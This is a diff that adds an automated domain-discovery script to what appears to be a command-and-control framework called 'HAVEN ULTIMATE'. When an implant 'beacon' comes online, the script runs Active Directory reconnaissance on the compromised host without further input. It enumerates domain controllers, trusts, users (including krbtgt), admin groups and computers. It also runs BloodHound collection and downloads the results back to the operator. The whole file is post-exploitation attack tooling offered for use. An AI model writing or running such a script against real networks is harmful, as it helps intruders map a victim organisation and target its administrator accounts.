@@ -1,0 +1,206 @@
+# ================================================================
+# HAVEN ULTIMATE — Domain Discovery Script
+# Discovers domain controllers, users, and groups
+# ================================================================
+
+# ─── Global Variables ────────────────────────────────────────────
+
+$domain_name = "";
+$domain_controllers = [];
+$domain_users = [];
+$domain_groups = [];
+$domain_admins = [];
+$domain_computers = [];
+$domain_discovered = false;
+
+# ─── Event Handlers ─────────────────────────────────────────────
+
+# Trigger when a beacon comes online
+on beacon_online {
+    console("[*] Beacon online: " + $1);
+    console("[*] Starting domain discovery on " + $1);
+    discover_domain($1);
+}
+
+# ─── Discovery Functions ───────────────────────────────────────
+
+# Discover the domain
+function discover_domain($implant_id) {
+    console("[*] Discovering domain from " + $implant_id);
+    
+    # Check if domain joined
+    console("[*] Checking domain join status...");
+    beacon($implant_id, "systeminfo | findstr Domain");
+    beacon($implant_id, "echo %USERDOMAIN%");
+    beacon($implant_id, "wmic computersystem get domain");
+    
+    # Find domain controllers
+    discover_dc($implant_id);
+    
+    # Enumerate users
+    enumerate_users($implant_id);
+    
+    # Enumerate groups
+    enumerate_groups($implant_id);
+    
+    # Enumerate computers
+    enumerate_computers($implant_id);
+    
+    # Enumerate domain admins
+    enumerate_admins($implant_id);
+    
+    $domain_discovered = true;
+}
+
+# Discover domain controllers
+function discover_dc($implant_id) {
+    console("[*] Finding domain controllers...");
+    
+    beacon($implant_id, "nltest /DCLIST");
+    beacon($implant_id, "nslookup -type=SRV _ldap._tcp.dc._msdcs.");
+    beacon($implant_id, "net time /domain");
+    beacon($implant_id, "echo %LOGONSERVER%");
+    beacon($implant_id, "whoami /all | findstr /i domain");
+    beacon($implant_id, "nltest /domain_trusts");
+    
+    # Use nslookup to find DCs
+    beacon($implant_id, "nslookup -type=SRV _kerberos._tcp.dc._msdcs.");
+    beacon($implant_id, "nslookup -type=SRV _ldap._tcp.dc._msdcs.");
+}
+
+# Enumerate domain users
+function enumerate_users($implant_id) {
+    console("[*] Enumerating domain users...");
+    
+    beacon($implant_id, "net user /domain");
+    beacon($implant_id, "net group \"Domain Users\" /domain");
+    beacon($implant_id, "wmic useraccount get name,domain /format:csv");
+    beacon($implant_id, "dsquery user -name * -limit 1000");
+    
+    # Get user details
+    beacon($implant_id, "net user Administrator /domain");
+    beacon($implant_id, "net user Guest /domain");
+    beacon($implant_id, "net user krbtgt /domain");
+}
+
+# Enumerate domain groups
+function enumerate_groups($implant_id) {
+    console("[*] Enumerating domain groups...");
+    
+    beacon($implant_id, "net group /domain");
+    beacon($implant_id, "net localgroup /domain");
+    beacon($implant_id, "net group \"Domain Admins\" /domain");
+    beacon($implant_id, "net group \"Enterprise Admins\" /domain");
+    beacon($implant_id, "net group \"Schema Admins\" /domain");
+    beacon($implant_id, "net group \"Domain Controllers\" /domain");
+    beacon($implant_id, "net group \"Domain Computers\" /domain");
+}
+
+# Enumerate domain computers
+function enumerate_computers($implant_id) {
+    console("[*] Enumerating domain computers...");
+    
+    beacon($implant_id, "net group \"Domain Computers\" /domain");
+    beacon($implant_id, "nslookup -type=SRV _ldap._tcp.dc._msdcs.");
+    beacon($implant_id, "dsquery computer -limit 1000");
+}
+
+# Enumerate domain admins
+function enumerate_admins($implant_id) {
+    console("[*] Enumerating domain admins...");
+    
+    beacon($implant_id, "net group \"Domain Admins\" /domain");
+    beacon($implant_id, "net group \"Enterprise Admins\" /domain");
+    beacon($implant_id, "net localgroup administrators /domain");
+    
+    # Get admin details
+    beacon($implant_id, "net group \"Domain Admins\" /domain | findstr /i /v comment");
+}
+
+# ─── LDAP Queries ──────────────────────────────────────────────
+
+# LDAP query function
+function ldap_query($implant_id, $query) {
+    console("[*] LDAP Query: " + $query);
+    beacon($implant_id, "ldapsearch -x -H ldap://" + $domain_name + " -b \"dc=" + $domain_name + "\" \"" + $query + "\"");
+}
+
+# Get domain SID
+function get_domain_sid($implant_id) {
+    console("[*] Getting domain SID...");
+    beacon($implant_id, "whoami /user | findstr S-1");
+    beacon($implant_id, "wmic useraccount where name='Administrator' get sid");
+}
+
+# ─── BloodHound Collection ─────────────────────────────────────
+
+# Collect BloodHound data
+function collect_bloodhound($implant_id) {
+    console("[*] Collecting BloodHound data from " + $implant_id);
+    beacon($implant_id, "SharpHound.exe -c All");
+    beacon($implant_id, "BloodHound.exe -c All");
+    beacon($implant_id, "python3 -c \"import bloodhound; bloodhound.collect()\"");
+    
+    # Download collected data
+    download($implant_id, "*.zip");
+    download($implant_id, "*.json");
+}
+
+# ─── Utility Functions ──────────────────────────────────────────
+
+# Store discovered data
+function store_domain_info($implant_id, $key, $value) {
+    console("[*] Domain info: " + $key + " -> " + $value);
+    # Store in appropriate list
+    if ($key == "dc") {
+        $domain_controllers = $domain_controllers + $value;
+    } elif ($key == "user") {
+        $domain_users = $domain_users + $value;
+    } elif ($key == "group") {
+        $domain_groups = $domain_groups + $value;
+    } elif ($key == "admin") {
+        $domain_admins = $domain_admins + $value;
+    } elif ($key == "computer") {
+        $domain_computers = $domain_computers + $value;
+    } elif ($key == "domain") {
+        $domain_name = $value;
+    }
+}
+
+# ─── Commands ────────────────────────────────────────────────────
+
+# Discover domain on demand
+function discover_now($implant_id) {
+    console("[*] Discovering domain on " + $implant_id);
+    discover_domain($implant_id);
+}
+
+# Show discovered domain info
+function show_domain() {
+    console("[*] Domain: " + $domain_name);
+    console("[*] Domain Controllers:");
+    foreach $dc in $domain_controllers {
+        console("  - " + $dc);
+    }
+    console("[*] Domain Admins:");
+    foreach $admin in $domain_admins {
+        console("  - " + $admin);
+    }
+    console("[*] Domain Users (" + size($domain_users) + "):");
+    foreach $user in $domain_users {
+        console("  - " + $user);
+    }
+}
+
+# Get domain admin list
+function get_admins() {
+    console("[*] Domain Admins:");
+    foreach $admin in $domain_admins {
+        console("  - " + $admin);
+    }
+}
+
+# ─── Console Registration ──────────────────────────────────────
+
+console("[*] Domain discovery script loaded");
+console("[*] Commands: discover_now <implant>, show_domain, get_admins, collect_bloodhound <implant>");
